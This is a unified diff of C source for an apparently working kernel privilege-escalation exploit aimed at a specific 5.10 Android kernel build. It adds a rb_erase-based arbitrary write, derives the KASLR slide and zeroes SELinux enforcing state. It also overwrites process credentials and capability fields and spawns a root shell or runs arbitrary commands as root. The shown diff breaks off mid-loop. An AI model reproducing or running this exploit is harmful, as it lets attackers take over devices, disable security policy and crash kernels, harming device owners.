@@ -44,10 +44,12 @@
  * does not work; the robust list supplies the delay.
  *
  * Modes:
- *   shell   interactive root shell
- *   verify  default; zero uid, setuid(0), print id and SELinux context
- *   leak    leak and print the target cred address, do not plant
- *   ids     probe trace event ids and identify the timer/cred slabs
+ *   (default) drop into an interactive root shell, then clear SELinux enforcing
+ *   se        only clear SELinux enforcing state (permissive), no cred write
+ *   shell     interactive root shell
+ *   verify    zero uid, setuid(0), print id and SELinux context
+ *   leak      leak and print the target cred address, do not plant
+ *   ids       probe trace event ids and identify the timer/cred slabs
  *
  * Build (API 34; API 21 fails TLS alignment for -static):
  *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
@@ -102,6 +104,32 @@
 /* struct cred: atomic_long_t usage at +0, kuid_t uid at +8, kgid_t gid +12. */
 #define CRED_UID_OFF 8ULL
 
+/*
+ * Link-time (pre-KASLR) addresses for this exact image
+ * (kernel 5.10.252-g6deb404545b9 from build 53145330026600520).
+ *
+ * LINK_TIMER_SITE is do_timer_create+0x94, the kzalloc() of struct k_itimer
+ * that timer_create() performs.  The kmem trace records its runtime address,
+ * and a 2 MB aligned KASLR slide preserves its low 21 bits.  Subtracting the
+ * link-time address therefore recovers the slide for the current boot.
+ */
+#define LINK_TIMER_SITE    0xffffffc0082bc860ULL
+#define LINK_SELINUX_STATE 0xffffffc00a9531d8ULL /* struct selinux_state, .bss */
+
+/*
+ * Harmless, observable image-data symbol used only to prove that the derived
+ * slide is valid for .data/.bss as well as .text:
+ *   int sysctl_perf_event_paranoid (currently -1; becomes 0 after the write)
+ * It lives in .data, is writable by its sysctl handler, and zeroing it (plus
+ * the adjacent perf_event_mlock int) cannot damage the kernel.
+ */
+#define LINK_PERF_PARANOID 0xffffffc00a6fa208ULL
+
+/* KASLR sanity window for arm64 VA_BITS=39: offset = 2^36 + (seed & mask). */
+#define KASLR_MIN 0x1000000000ULL
+#define KASLR_MAX 0x3000000000ULL
+#define KASLR_ALIGN 0x200000ULL
+
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
 
@@ -127,9 +155,38 @@ static _Atomic int g_burst, g_stop_spray;
 static int g_ready_w = -1, g_ack_r = -1, g_tid_w = -1;
 static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
+static unsigned long long g_timer_site;
+static unsigned long long g_slide;
 static unsigned g_timer_low21;
 static unsigned g_cred_low21;
 static int g_held;
+/*
+ * Value placed in the forged rb_node's __rb_parent_color.  rb_erase()'s
+ * left-only branch copies this value into rb_left (our write target), so
+ * it selects what gets written: 0 for a NULL store, 1 to write a single
+ * 0x01 byte at the target (parent is still NULL because pc & ~3 == 0).
+ */
+static unsigned long long g_plant_pc;
+/*
+ * When g_pc_delta_mode is set, run_plant() ignores the caller's g_plant_pc
+ * and instead writes (slab_base + g_pc_delta), where slab_base is derived
+ * from this plant's own freed slab.  That keeps rb_erase's parent+8 /
+ * parent+16 side effects inside the very payload buffer we just sprayed.
+ */
+static int g_pc_delta_mode;
+static unsigned long long g_pc_delta;
+/*
+ * EXPERIMENTAL / DO NOT ENABLE.  When set, build_zero() puts the write
+ * target in the forged node's rb_right (offset +8) instead of rb_left
+ * (+0x10), leaving rb_left NULL, so rb_erase()'s first branch stores the
+ * raw pc.  That would preserve CAP_CHOWN/CAP_DAC_OVERRIDE, but two
+ * on-device attempts (2026-12-05) panicked the kernel and rebooted the
+ * headset immediately after the plant, before the child was reaped.
+ * The default is 0; `rchild` is refused below.
+ */
+static int g_rb_right;
+/* Opt-in from argv; only the cap_inheritable/cap_permitted writes use it. */
+static int g_rchild_opt;
 
 static unsigned g_ev_kmem_alloc, g_ev_page_alloc, g_ev_page_free;
 
@@ -553,12 +610,21 @@ static int discover_event_ids(void)
     set_event("kmem_cache_free", 0);
     enable_exploit_events();
 
-    trace_start();
-    gen_timers();
-    usleep(20000);
-    trace_stop();
-    n = read_cpu(g_cpu, buf, 16UL << 20);
-    g_ev_kmem_alloc = n > 0 ? find_timer_type(buf, (size_t)n) : 0;
+    /*
+     * The first trace pass after a fresh boot is often empty on this build
+     * (the per-cpu ring/enable pipeline appears to need a warm-up), so retry
+     * the timer-id probe a few times instead of failing the whole run.
+     */
+    g_ev_kmem_alloc = 0;
+    for (int probe = 0; probe < 6 && !g_ev_kmem_alloc; probe++) {
+        trace_start();
+        gen_timers();
+        gen_timers();
+        usleep(20000 + (useconds_t)probe * 10000);
+        trace_stop();
+        n = read_cpu(g_cpu, buf, 16UL << 20);
+        g_ev_kmem_alloc = n > 0 ? find_timer_type(buf, (size_t)n) : 0;
+    }
 
     trace_start();
     gen_pages();
@@ -688,8 +754,10 @@ static unsigned long long calib_pass(int nt, unsigned char *raw,
         }
     if (unit_site)
         g_timer_low21 = (unsigned)(unit_site & 0x1fffff);
-    logf("[base] pass nt=%d made=%d best=%#llx count=%d low21=%#x\n",
-         nt, made, best, bestc, g_timer_low21);
+    if (unit_site)
+        g_timer_site = unit_site;
+    logf("[base] pass nt=%d made=%d best=%#llx count=%d low21=%#x site=%#llx\n",
+         nt, made, best, bestc, g_timer_low21, g_timer_site);
     *outc = bestc;
     return best;
 }
@@ -927,12 +995,20 @@ static void build_zero(unsigned char *buf, size_t off, unsigned long long target
 {
     memset(buf, 0, SOCKBUF);
     /*
-     * The forged timerqueue node lives at the stale node offset.  With
-     * rb_left = target and rb_right = NULL, rb_erase()'s left-only case
-     * performs a NULL write at target + offsetof(rb_node, rb_right).  We
-     * pass the cred base so the write lands on cred->uid (cred + 8).
+     * The forged node lives at the stale node offset.  rb_erase()'s
+     * left-only branch (rb_right == NULL) copies __rb_parent_color into
+     * rb_left, so this is a write-what-where: the value written is
+     * g_plant_pc and the address is `target`.  With g_plant_pc == 0 it is
+     * an 8-byte NULL store (verified on-device against
+     * sysctl_perf_event_paranoid).  With g_plant_pc == 1 the low bit sets
+     * the colour and `pc & ~3` is still NULL, so the same path safely
+     * writes 0x0000000000000001.
      */
-    *(unsigned long long *)(buf + off + 0x10) = target;
+    *(unsigned long long *)(buf + off) = g_plant_pc;
+    if (g_rb_right)
+        *(unsigned long long *)(buf + off + 8) = target;
+    else
+        *(unsigned long long *)(buf + off + 0x10) = target;
 }
 
 static int wait_zombie(pid_t pid, siginfo_t *si)
@@ -1132,7 +1208,25 @@ static void run_plant(unsigned long long target, int tag,
 
     if (!payload)
         park_forever("payload alloc failed");
+    if (g_pc_delta_mode) {
+        /*
+         * The victim slab is an order-1 (8 KB) allocation, so it is 8 KB
+         * aligned.  V is the timer object inside it, hence V & ~0x1fff is
+         * the true slab base.  (Page-aligning V+NODE_OFF would instead
+         * pick the second page whenever the object lives there, pushing
+         * the rb_erase parent+8/parent+16 side effects out of our buffer.)
+         */
+        unsigned long long base = V & ~0x1fffULL;
+
+        g_plant_pc = base + g_pc_delta;
+    }
     build_zero(payload, off, target);
+    logf("[build] tag=%d pc=%#llx off=%#zx target=%#llx "
+         "n0=%#llx n8=%#llx n16=%#llx\n",
+         tag, g_plant_pc, off, target,
+         *(unsigned long long *)(payload + off),
+         *(unsigned long long *)(payload + off + 8),
+         *(unsigned long long *)(payload + off + 0x10));
 
     atomic_store(&g_burst, 1);
     pthread_t th[SPRAY_THREADS];
@@ -1196,6 +1290,192 @@ static void run_plant(unsigned long long target, int tag,
     free(payload);
 }
 
+/*
+ * ------------------------------------------------------------------
+ * KASLR slide and SELinux permissive
+ * ------------------------------------------------------------------
+ */
+
+/*
+ * The calibration pass creates POSIX timers, so the kmem trace contains the
+ * absolute runtime address of do_timer_create+0x94.  KASLR only shifts the
+ * image by a multiple of 2 MB, so the low 21 bits are invariant and the
+ * difference from the link-time address is the exact slide for this boot.
+ */
+static unsigned long long derive_slide(void)
+{
+    unsigned long long s;
+
+    if (!g_timer_site || g_timer_site < LINK_TIMER_SITE)
+        return 0;
+    s = g_timer_site - LINK_TIMER_SITE;
+    if (s & (KASLR_ALIGN - 1))
+        return 0;
+    if (s < KASLR_MIN || s > KASLR_MAX)
+        return 0;
+    return s;
+}
+
+static int read_enforce(void)
+{
+    char b[16];
+    ssize_t n;
+    int fd = open("/sys/fs/selinux/enforce", O_RDONLY);
+    int v = -1;
+
+    if (fd < 0)
+        return -1;
+    n = read(fd, b, sizeof(b) - 1);
+    close(fd);
+    if (n <= 0)
+        return -1;
+    b[n] = 0;
+    if (sscanf(b, "%d", &v) != 1)
+        return -1;
+    return v;
+}
+
+static int read_int_file(const char *path)
+{
+    char b[32];
+    ssize_t n;
+    int fd = open(path, O_RDONLY);
+    int v = -1;
+
+    if (fd < 0)
+        return -1;
+    n = read(fd, b, sizeof(b) - 1);
+    close(fd);
+    if (n <= 0)
+        return -1;
+    b[n] = 0;
+    if (sscanf(b, "%d", &v) != 1)
+        return -1;
+    return v;
+}
+
+/*
+ * struct selinux_state begins with:
+ *   bool enforcing;      // offset 0 (CONFIG_SECURITY_SELINUX_DEVELOP=y)
+ *   bool checkreqprot;   // offset 1
+ *   bool initialized;    // offset 2
+ *   bool policycap[..];  // offset 3
+ * The verified primitive is a single 8-byte NULL store at `target` itself
+ * (measured: a base-target write to sysctl_perf_event_paranoid changed
+ * /proc/sys/kernel/perf_event_paranoid, not the +8 neighbour).  So target =
+ * selinux_state clears enforcing and the adjacent bools.  Bytes 0..15 are
+ * only bools/padding; status_page is at +16, so the pointer fields are not
+ * touched.  getenforce reads state->enforcing directly.
+ */
+static int zero_selinux(unsigned char *raw, struct ev *evs)
+{
+    unsigned long long sel, target;
+
+    if (!g_slide) {
+        logf("[-] no verified KASLR slide; refusing selinux write\n");
+        return -1;
+    }
+    sel = LINK_SELINUX_STATE + g_slide;
+
+    /*
+     * The forged node has rb_left = target, rb_right = NULL and
+     * __rb_parent_color = 0; rb_erase()'s left-only branch stores the
+     * (zero) parent colour at rb_left, i.e. an 8-byte NULL at `target`.
+     * target = selinux_state therefore zeroes enforcing exactly.
+     */
+    target = sel;
+    logf("[+] runtime selinux_state=%#llx target=%#llx\n", sel, target);
+
+    /*
+     * A "burst hit" only proves the 8K slab was reclaimed by an order-1
+     * compound allocation; it does not prove the payload bytes won.  Keep
+     * planting and check the observable effect.  A miss holds a zombie,
+     * which is safe only while this process stays alive, so the caller
+     * parks at the end whenever g_held is nonzero.
+     */
+    for (int attempt = 0; attempt < 8; attempt++) {
+        struct plant_res r;
+
+        memset(&r, 0, sizeof(r));
+        logf("[+] selinux plant attempt %d/8\n", attempt + 1);
+        run_plant(target, 1, &r, raw, evs);
+        int e = read_enforce();
+
+        logf("[+] after plant: hit=%d held=%u enforce=%d\n",
+             r.ok, g_held, e);
+        if (e == 0)
+            return 0;
+    }
+    logf("[-] selinux zero-write did not change enforcing\n");
+    return -1;
+}
+
+/*
+ * The NULL store above also clears `initialized` (offset 2).  With
+ * initialized == 0 the kernel treats SELinux as not-yet-loaded:
+ * security_compute_av() allows everything, but context queries such as
+ * /proc/self/attr/current return -EINVAL.  That is "disabled", not
+ * "permissive", and some Android services dislike it.
+ *
+ * The same rb_erase() primitive can write 0x01 instead of 0x00: set the
+ * forged node's __rb_parent_color to 1.  __rb_parent(1) == NULL, so the
+ * parent branch is never taken (same safe path), and the store writes
+ * 1 to rb_left.  Pointing that at selinux_state + 2 sets
+ * state->initialized = true while leaving state->enforcing == 0, so the
+ * policy stays loaded and permissive, and no SID table is rebuilt.
+ */
+static int selinux_initialized_probe(void)
+{
+    char b[256];
+    int fd = open("/proc/self/attr/current", O_RDONLY | O_CLOEXEC);
+    ssize_t n;
+
+    if (fd < 0)
+        return 0;
+    n = read(fd, b, sizeof(b) - 1);
+    close(fd);
+    return n > 0;
+}
+
+static int restore_initialized(unsigned char *raw, struct ev *evs)
+{
+    unsigned long long sel, target;
+    unsigned long long saved_pc = g_plant_pc;
+
+    if (!g_slide)
+        return -1;
+    if (selinux_initialized_probe()) {
+        logf("[+] selinux already reports initialized\n");
+        return 0;
+    }
+
+    sel = LINK_SELINUX_STATE + g_slide;
+    target = sel + 2; /* state->initialized */
+    g_plant_pc = 1;
+    logf("[+] restoring selinux_state.initialized at %#llx\n", target);
+
+    for (int attempt = 0; attempt < 8; attempt++) {
+        struct plant_res r;
+
+        memset(&r, 0, sizeof(r));
+        logf("[+] init plant attempt %d/8\n", attempt + 1);
+        run_plant(target, 1, &r, raw, evs);
+        if (selinux_initialized_probe()) {
+            g_plant_pc = saved_pc;
+            logf("[+] SELINUX_INITIALIZED_RESTORED\n");
+            return 0;
+        }
+        logf("[+] after init plant: hit=%d held=%u initialized=0\n",
+             r.ok, g_held);
+    }
+
+    g_plant_pc = saved_pc;
+    logf("[-] could not restore selinux initialized\n");
+    return -1;
+}
+
+
+
 /* ------------------------------------------------------------------ */
 /* cred leak                                                           */
 /* ------------------------------------------------------------------ */
@@ -1215,7 +1495,7 @@ static void run_plant(unsigned long long target, int tag,
  */
 static unsigned long long leak_cred(unsigned char *raw, struct ev *evs,
                                     pid_t *out_pid, int *out_go, int *out_st,
-                                    int shell_mode)
+                                    int shell_mode, const char *cmd)
 {
     for (int attempt = 0; attempt < 4; attempt++) {
         int go[2], st[2];
@@ -1245,12 +1525,16 @@ static unsigned long long leak_cred(unsigned char *raw, struct ev *evs,
             if (read(3, &ch, 1) != 1)
                 _exit(126);
             {
-                char *const av[] = { (char *)"/proc/self/exe", (char *)"wait",
-                                     (char *)(shell_mode ? "shell" : "verify"),
-                                     NULL };
+                char *const av_run[] = { (char *)"/proc/self/exe", (char *)"wait",
+                                         (char *)"run", (char *)cmd, NULL };
+                char *const av_shell[] = { (char *)"/proc/self/exe", (char *)"wait",
+                                           (char *)"shell", NULL };
+                char *const av_verify[] = { (char *)"/proc/self/exe", (char *)"wait",
+                                            (char *)"verify", NULL };
                 char *const ep[] = { (char *)"PATH=/system/bin:/system/xbin", NULL };
 
-                execve("/proc/self/exe", av, ep);
+                execve("/proc/self/exe",
+                       cmd ? av_run : (shell_mode ? av_shell : av_verify), ep);
             }
             _exit(127);
         }
@@ -1361,7 +1645,7 @@ static unsigned long long leak_cred(unsigned char *raw, struct ev *evs,
 /* child / worker                                                      */
 /* ------------------------------------------------------------------ */
 
-static int wait_child_main(int shell_mode)
+static int wait_child_main(int shell_mode, const char *cmd)
 {
     struct child_report rep;
     char ch;
@@ -1425,12 +1709,66 @@ static int wait_child_main(int shell_mode)
         _exit(3);
     }
 
+    /*
+     * Dump the live credential sets before exec.  /proc/self/status reads the
+     * task's current cred, so CapInh/CapPrm/CapEff/CapAmb here show exactly
+     * what the kernel will feed into cap_bprm_creds_from_file().
+     */
     {
-        char *const envp[] = { (char *)"PATH=/system/bin:/system/xbin", NULL };
+        char b[8192];
+        int f = open("/proc/self/status", O_RDONLY);
 
-        if (shell_mode) {
+        if (f >= 0) {
+            ssize_t n = read(f, b, sizeof(b) - 1);
+
+            close(f);
+            if (n > 0) {
+                char *p = b;
+
+                b[n] = 0;
+                while (p && *p) {
+                    char *nl = strchr(p, '\n');
+
+                    if (nl)
+                        *nl = 0;
+                    if (!strncmp(p, "Cap", 3) || !strncmp(p, "NoNewPrivs", 10) ||
+                        !strncmp(p, "Seccomp", 7))
+                        logf("[pre-exec] %s\n", p);
+                    p = nl ? nl + 1 : NULL;
+                }
+            }
+        }
+        f = open("/proc/self/attr/current", O_RDONLY);
+        if (f >= 0) {
+            ssize_t n = read(f, b, sizeof(b) - 1);
+
+            close(f);
+            if (n > 0) {
+                b[n] = 0;
+                b[strcspn(b, "\n")] = 0;
+                logf("[pre-exec] context=%s\n", b);
+            }
+        }
+    }
+
+    {
+        char *const envp[] = {
+            (char *)"PATH=/system/bin:/system/xbin",
+            (char *)"HOME=/data/local/tmp",
+            (char *)"TERM=xterm-256color",
+            (char *)"PS1=root@quest:\\w # ",
+            NULL
+        };
+
+        if (cmd) {
+            char *const av[] = { (char *)"sh", (char *)"-c", (char *)cmd, NULL };
+
+            logf("[child] running command as root: %s\n", cmd);
+            execve("/system/bin/sh", av, envp);
+        } else if (shell_mode) {
             char *const av[] = { (char *)"sh", (char *)"-i", NULL };
 
+            logf("[child] dropping to interactive root shell (uid 0)\n");
             execve("/system/bin/sh", av, envp);
         } else {
             char *const av[] = { (char *)"sh", (char *)"-c",
@@ -1444,28 +1782,142 @@ static int wait_child_main(int shell_mode)
     _exit(5);
 }
 
+/* Read a blocked child's live cred via /proc/<pid>/status (capability lines). */
+static void dump_child_caps(const char *tag, pid_t pid)
+{
+    char path[64], b[8192];
+    int f;
+
+    snprintf(path, sizeof(path), "/proc/%d/status", (int)pid);
+    f = open(path, O_RDONLY);
+    if (f < 0) {
+        logf("[%s] open %s failed\n", tag, path);
+        return;
+    }
+    ssize_t n = read(f, b, sizeof(b) - 1);
+
+    close(f);
+    if (n <= 0)
+        return;
+    b[n] = 0;
+    {
+        char *p = b;
+
+        while (p && *p) {
+            char *nl = strchr(p, '\n');
+
+            if (nl)
+                *nl = 0;
+            if (!strncmp(p, "Cap", 3))
+                logf("[%s] %s\n", tag, p);
+            p = nl ? nl + 1 : NULL;
+        }
+    }
+}
+
 static int worker_main(int argc, char **argv)
 {
     unsigned char *raw;
     struct ev *evs;
-    int shell_mode = 0, leak_only = 0, ids_mode = 0;
+    int shell_mode = 0, leak_only = 0, ids_mode = 0, se_mode = 0, diag_mode = 0;
+    int cred_only = 0, cap_mode = 0;
+    /*
+     * This kernel's struct cred layout differs from a naive source-order
+     * assumption.  Verified from the syscall disassembly:
+     *   usage @0 (4 bytes), uid @4, gid @8, suid @12, euid @20, egid @24,
+     *   fsuid @28, fsgid @32.
+     * The rb_erase primitive stores 8 zero bytes at the target, so
+     * target = cred+4 clears uid and gid in one shot without touching
+     * usage (which would break refcounting).
+     */
+    unsigned long long cred_delta = 4;
+    const char *root_cmd = NULL;
     int argi = 1;
 
     setvbuf(stdout, NULL, _IONBF, 0);
-    if (argc > argi && !strcmp(argv[argi], "wait"))
-        return wait_child_main(argc > argi + 1 && !strcmp(argv[argi + 1], "shell"));
-    if (argc > argi && !strcmp(argv[argi], "shell")) {
+    if (argc > argi && !strcmp(argv[argi], "wait")) {
+        int sm = 0;
+        const char *cmd = NULL;
+
+        if (argc > argi + 1) {
+            if (!strcmp(argv[argi + 1], "shell") || !strcmp(argv[argi + 1], "sh"))
+                sm = 1;
+            else if (!strcmp(argv[argi + 1], "run") && argc > argi + 2)
+                cmd = argv[argi + 2];
+        }
+        return wait_child_main(sm, cmd);
+    }
+    if (argc > argi && (!strcmp(argv[argi], "shell") || !strcmp(argv[argi], "sh"))) {
         shell_mode = 1;
         argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "run")) {
+        if (argc > argi + 1)
+            root_cmd = argv[argi + 1];
+        argi += 2;
     } else if (argc > argi && !strcmp(argv[argi], "leak")) {
         leak_only = 1;
         argi++;
     } else if (argc > argi && !strcmp(argv[argi], "ids")) {
         ids_mode = 1;
         argi++;
+    } else if (argc > argi && (!strcmp(argv[argi], "se") ||
+                               !strcmp(argv[argi], "selinux") ||
+                               !strcmp(argv[argi], "permissive"))) {
+        se_mode = 1;
+        argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "diag")) {
+        diag_mode = 1;
+        argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "caps")) {
+        /*
+         * uid 0 plus CAP_SYS_ADMIN: clear cred->securebits (drops
+         * SECURE_NOROOT) and set cred->cap_inheritable to a kernel pointer
+         * whose low bits grant the capabilities the Magisk payload needs.
+         * The pointer's bit 21 supplies CAP_SYS_ADMIN; see the cap block in
+         * the main flow.
+         */
+        cred_only = 1;
+        cap_mode = 1;
+        cred_delta = 4;
+        argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "cred")) {
+        cred_only = 1;
+        argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "cred8")) {
+        cred_only = 1;
+        cred_delta = 8;
+        argi++;
+    } else if (argc > argi && !strcmp(argv[argi], "cred4")) {
+        cred_only = 1;
+        cred_delta = 4;
+        argi++;
     } else if (argc > argi && !strcmp(argv[argi], "verify")) {
         argi++;
+    } else {
+        /* Default: drop into an interactive root shell once uid 0 is reached. */
+        shell_mode = 1;
     }
+
+    /* Optional flag: use the rb_right branch so low capability bits survive. */
+    for (int i = 1; i < argc; i++) {
+        if (!strcmp(argv[i], "rchild"))
+            g_rchild_opt = 1;
+    }
+    if (g_rchild_opt) {
+        logf("[-] refusing rchild: the rb_right store panics in "
+             "rb_erase/rb_leftmost on this kernel (verified twice); "
+             "staying on the proven left-only path\n");
+        return 1;
+    }
+
+    /* cred/cred4/cred8 may be combined with `run <cmd>` to skip SELinux. */
+    if (cred_only && argc > argi && !strcmp(argv[argi], "run")) {
+        if (argc > argi + 1)
+            root_cmd = argv[argi + 1];
+        argi += 2;
+    }
+    if (cap_mode && !root_cmd)
+        root_cmd = "id; grep -E 'Cap(Inh|Prm|Eff|Bnd|Amb)' /proc/self/status";
 
     raw = malloc(48u << 20);
     evs = malloc(sizeof(*evs) * 400000);
@@ -1490,6 +1942,86 @@ static int worker_main(int argc, char **argv)
         return 1;
     }
     logf("[+] base=%#llx\n", g_base);
+
+    g_slide = derive_slide();
+    if (g_slide)
+        logf("[+] kaslr slide=%#llx timer_site=%#llx selinux_state=%#llx\n",
+             g_slide, g_timer_site, LINK_SELINUX_STATE + g_slide);
+    else
+        logf("[!] could not derive KASLR slide (timer_site=%#llx); "
+             "selinux write disabled\n", g_timer_site);
+
+    if (diag_mode) {
+        /*
+         * Readable, writable image .data ints used to prove the derived
+         * slide for image data and to disambiguate the exact store offset.
+         * The 16-byte window at LINK_PERF_PARANOID holds only plain ints,
+         * so a NULL store in either half is harmless:
+         *   +0  sysctl_perf_event_paranoid      (readable /proc value)
+         *   +8  sysctl_perf_event_sample_rate
+         *   +12 sysctl_perf_cpu_time_max_percent (readable /proc value)
+         * Passing the base (not base-8) makes the target+0 and target+8
+         * models both observable: paranoid changes in one, cpu_max in the
+         * other.
+         */
+        const char *pp = "/proc/sys/kernel/perf_event_paranoid";
+        const char *pc = "/proc/sys/kernel/perf_cpu_time_max_percent";
+        int p0 = read_int_file(pp), c0 = read_int_file(pc);
+        unsigned long long target;
+
+        if (!g_slide) {
+            logf("[-] no verified KASLR slide; refusing diag write\n");
+            return 1;
+        }
+        target = LINK_PERF_PARANOID + g_slide;
+        logf("[diag] base target=%#llx paranoid=%d cpu_max=%d\n",
+             target, p0, c0);
+        for (int attempt = 0; attempt < 6; attempt++) {
+            struct plant_res r;
+            int p1, c1;
+
+            memset(&r, 0, sizeof(r));
+            logf("[diag] plant attempt %d/6\n", attempt + 1);
+            run_plant(target, 1, &r, raw, evs);
+            p1 = read_int_file(pp);
+            c1 = read_int_file(pc);
+            logf("[diag] after plant: hit=%d held=%u paranoid=%d cpu_max=%d\n",
+                 r.ok, g_held, p1, c1);
+            if ((p1 != p0 && p1 >= 0) || (c1 != c0 && c1 >= 0)) {
+                logf("[+] DIAG_IMAGE_WRITE_OK paranoid %d->%d cpu_max %d->%d\n",
+                     p0, p1, c0, c1);
+                if (g_held)
+                    park_forever("diag ok with held zombies");
+                return 0;
+            }
+        }
+        logf("[-] DIAG_IMAGE_WRITE_FAILED\n");
+        if (g_held)
+            park_forever("diag failed with held zombies");
+        return 1;
+    }
+
+    if (se_mode) {
+        int before = read_enforce();
+        int rc;
+
+        logf("[+] selinux enforce before=%d\n", before);
+        rc = zero_selinux(raw, evs);
+        logf("[+] selinux enforce after=%d\n", read_enforce());
+        if (!rc && read_enforce() == 0) {
+            logf("[+] SELINUX_PERMISSIVE_OK\n");
+            /*
+             * Do this even if a miss already holds a zombie: the device
+             * has to be rebooted afterwards either way, and leaving
+             * initialized=0 makes SELinux look "disabled" (context
+             * queries fail) rather than permissive.
+             */
+            (void)restore_initialized(raw, evs);
+        }
+        if (g_held)
+            park_forever("selinux mode finished with a held failed-plant zombie");
+        return rc ? 1 : 0;
+    }
 
     if (ids_mode) {
         /* Timer slab identity. */
@@ -1537,7 +2069,7 @@ static int worker_main(int argc, char **argv)
         /* Cred slab identity via exec + setuid. */
         pid_t C = -1;
         int go_fd = -1, st_fd = -1;
-        unsigned long long R = leak_cred(raw, evs, &C, &go_fd, &st_fd, 0);
+        unsigned long long R = leak_cred(raw, evs, &C, &go_fd, &st_fd, 0, NULL);
 
         if (R) {
             logf("[ids] cred=%#llx target=%#llx cred_req=%#llx cred_alloc=%#llx "
@@ -1558,7 +2090,7 @@ static int worker_main(int argc, char **argv)
 
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
-    unsigned long long R = leak_cred(raw, evs, &C, &go_fd, &st_fd, shell_mode);
+    unsigned long long R = leak_cred(raw, evs, &C, &go_fd, &st_fd, shell_mode, root_cmd);
 
     if (!R) {
         logf("[-] cred leak failed\n");
@@ -1580,12 +2112,251 @@ static int worker_main(int argc, char **argv)
     struct plant_res r;
 
     memset(&r, 0, sizeof(r));
-    for (int a = 0; a < 3 && !r.ok; a++) {
-        logf("[+] plant attempt %d/3\n", a + 1);
-        run_plant(R, 1, &r, raw, evs);
+    for (int a = 0; a < 10 && !r.ok; a++) {
+        logf("[+] plant attempt %d/10 (cred target=%#llx)\n", a + 1,
+             R + cred_delta);
+        run_plant(R + cred_delta, 1, &r, raw, evs);
     }
     if (!r.ok)
         park_forever("no successful plant");
+
+    /*
+     * The first write only clears uid/gid; the effective ids stay at the
+     * launching shell's 2000.  A root task with uid != euid is
+     * non-dumpable, and /proc is mounted hidepid=invisible, so magiskd
+     * gets ENOENT opening /proc/<su client>/cwd and aborts.  Clear
+     * euid/egid as well.  At exec cap_bprm_creds_from_file() then sets
+     * suid/sgid/fsuid/fsgid from euid/egid, so the whole credential is 0
+     * and the client is visible to the daemon.
+     */
+    memset(&r, 0, sizeof(r));
+    g_plant_pc = 0;
+    for (int a = 0; a < 10 && !r.ok; a++) {
+        logf("[+] plant attempt %d/10 (cred euid/egid target=%#llx)\n",
+             a + 1, R + 20);
+        run_plant(R + 20, 2, &r, raw, evs);
+    }
+    if (!r.ok)
+        park_forever("no successful euid/egid plant");
+
+    if (cap_mode) {
+        unsigned long long saved_pc = g_plant_pc;
+        unsigned long long X = 0;
+        int sb_ok = 0, bset_ok = 0, inh_ok = 0, inh2_ok = 0;
+        int perm_ok = 0, amb_ok = 0;
+
+        /*
+         * cred layout (verified against the disassembly): securebits @36,
+         * cap_inheritable @40, cap_permitted @48, cap_effective @56,
+         * cap_bset @64, cap_ambient @72.  The shell runs with
+         * SECURE_NOROOT set, so a plain root exec yields no capabilities.
+         *
+         * Two independent ways to make an exec'd child privileged:
+         *   a) clear securebits bit 0 (SECURE_NOROOT).  Then
+         *      handle_privileged_root() computes
+         *        cap_permitted = cap_bset | cap_inheritable
+         *      with effective=true, so inheritable carries the bits.
+         *   b) sans securebits, set cap_permitted = cap_inheritable =
+         *      cap_ambient = X.  Then cap_effective' = cap_ambient = X.
+         * Do both and the child is privileged either way.  The ambient
+         * invariant (ambient subset permitted & inheritable) must hold at
+         * exec time, so ambient is only written after permitted landed.
+         *
+         * X is chosen inside the slab we just reclaimed: base+0x1fe7
+         * keeps rb_erase's parent+8 / parent+16 side effects inside that
+         * same 8 KB buffer, while bits >=13 (which the 0x1fe7 delta cannot
+         * reach) come from the 8 KB-aligned slab base.  We need bit 18
+         * (CAP_SYS_CHROOT) AND bit 21 (CAP_SYS_ADMIN): mntns_install()
+         * checks ns_capable(user_ns, CAP_SYS_CHROOT) and
+         * ns_capable(mnt_ns->user_ns, CAP_SYS_ADMIN) before allowing
+         * setns(CLONE_NEWNS).  Bit 19 (CAP_SYS_PTRACE) is kept for the
+         * hidepid=invisible /proc reads.
+         */
+        g_pc_delta_mode = 0;
+
+        /* (1) 8-byte NULL store at cred+36 clears securebits (+pI low word). */
+        g_plant_pc = 0;
+        for (int a = 0; a < 16 && !sb_ok; a++) {
+            struct plant_res s;
+
+            memset(&s, 0, sizeof(s));
+            logf("[+] caps securebits attempt %d (cred+36)\n", a + 1);
+            run_plant(R + 36, 2, &s, raw, evs);
+            sb_ok = s.ok;
+        }
+        logf("[+] caps securebits %s\n", sb_ok ? "OK" : "FAILED");
+        dump_child_caps("after-sb", C);
+
+        /*
+         * For the rb_right variant, clear cap_bset at cred+64 first.  The
+         * permitted write at cred+48 is followed by rb_next() reading
+         * target+16 == cred+64; leaving 0xc0 there would make rb_next()
+         * dereference 0xd0.  bset 0xc0 is a subset of X (X & 0xc0 == 0xc0),
+         * so clearing it does not change the resulting permitted set:
+         * handle_privileged_root() computes cap_bset | cap_inheritable.
+         */
+        if (g_rchild_opt) {
+            g_plant_pc = 0;
+            for (int a = 0; a < 16 && !bset_ok; a++) {
+                struct plant_res s;
+
+                memset(&s, 0, sizeof(s));
+                logf("[+] caps bset attempt %d (cred+64)\n", a + 1);
+                run_plant(R + 64, 5, &s, raw, evs);
+                bset_ok = s.ok;
+            }
+            logf("[+] caps bset %s\n", bset_ok ? "OK" : "FAILED");
+            dump_child_caps("after-bset", C);
+        }
+
+        /* (2) Acquire a held slab whose base carries bits 18, 19 and 21
+         *     (CAP_SYS_CHROOT, CAP_SYS_PTRACE, CAP_SYS_ADMIN).  This scratch
+         *     plant targets cred+40 and leaves a placeholder there; the value
+         *     is overwritten in (3).  The plant's slab stays queued in the
+         *     socket spray, so X remains mapped for later plants.  Successful
+         *     plants that miss the bit pattern are reaped, so extra attempts
+         *     cost no held zombies. */
+        int rchild_saved = g_rchild_opt;
+
+        g_rb_right = 0; /* scratch only needs a hit; keep the proven path */
+        for (int a = 0; a < 48 && !inh_ok; a++) {
+            struct plant_res s;
+            unsigned long long base;
+
+            memset(&s, 0, sizeof(s));
+            g_pc_delta_mode = 1;
+            g_pc_delta = 0x1fe7ULL;
+            logf("[+] caps scratch attempt %d (cred+40)\n", a + 1);
